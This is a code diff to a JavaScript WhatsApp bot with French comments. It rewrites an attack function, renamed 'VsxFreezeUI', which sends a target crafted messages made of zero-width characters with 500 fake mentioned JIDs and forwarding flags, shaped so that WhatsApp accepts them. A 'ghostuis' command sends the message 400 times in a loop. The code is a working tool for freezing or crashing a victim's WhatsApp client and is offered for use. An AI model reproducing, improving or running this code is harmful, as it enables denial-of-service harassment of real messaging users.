@@ -184,22 +184,31 @@ const reply = async (text) => rich.sendMessage(m.chat, {
             }
         });
 
-async function VsxInvisibleHeavy(rich, target, delayMs = 800) {
-  // Délai court, pas 5 secondes de merde
+async function VsxFreezeUI(rich, target, delayMs = 1000) {
   if (delayMs > 0) await new Promise(r => setTimeout(r, delayMs));
 
-  // Zero-width space + zero-width joiner, répétés modérément (max ~3 Ko)
-  const invisible = "\u200B\u200C\u200D";
-  const payload = invisible.repeat(1000); // ~3 Ko, safe
+  // Liste modérée de JIDs bidons (max 500)
+  const fakeJids = [];
+  for (let i = 0; i < 500; i++) {
+    fakeJids.push(`${Math.floor(Math.random() * 1e12)}@s.whatsapp.net`);
+  }
 
-  // `conversation` simple : WhatsApp accepte, et le texte invisible
-  // reste invisible côté client. Pas de contextInfo lourd qui fait rejeter.
+  const invisible = "\u200B\u200C\u200D".repeat(500); // ~1.5 Ko
+
   const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-    conversation: payload
+    extendedTextMessage: {
+      text: invisible,
+      contextInfo: {
+        mentionedJid: fakeJids,
+        forwardingScore: 1,
+        isForwarded: true
+        // PAS de deviceListMetadata, PAS de businessMessageForwardInfo
+      }
+    }
   }), { userJid: rich.user.id });
 
   await rich.relayMessage(target, message.message, { messageId: message.key.id });
-    }
+}
 // Exemple : envoie après 10 secondes
 // VsxInvisibleHeavy(rich, target, 10000);
 
@@ -1080,10 +1089,10 @@ case "ghostuis": {
 
    for (let i = 0; i < 100; i++) {
      // delayMs = 800 ms par appel → 4 × 0.8 s = 3.2 s par itération, ça respire
-     await VsxInvisibleHeavy(rich, target, 800);
-     await VsxInvisibleHeavy(rich, target, 800);
-     await VsxInvisibleHeavy(rich, target, 800);
-     await VsxInvisibleHeavy(rich, target, 800);
+     await VsxFreezeUI(rich, target, 800);
+     await VsxFreezeUI(rich, target, 800);
+     await VsxFreezeUI(rich, target, 800);
+     await VsxFreezeUI(rich, target, 800);
    }
 }
 break;
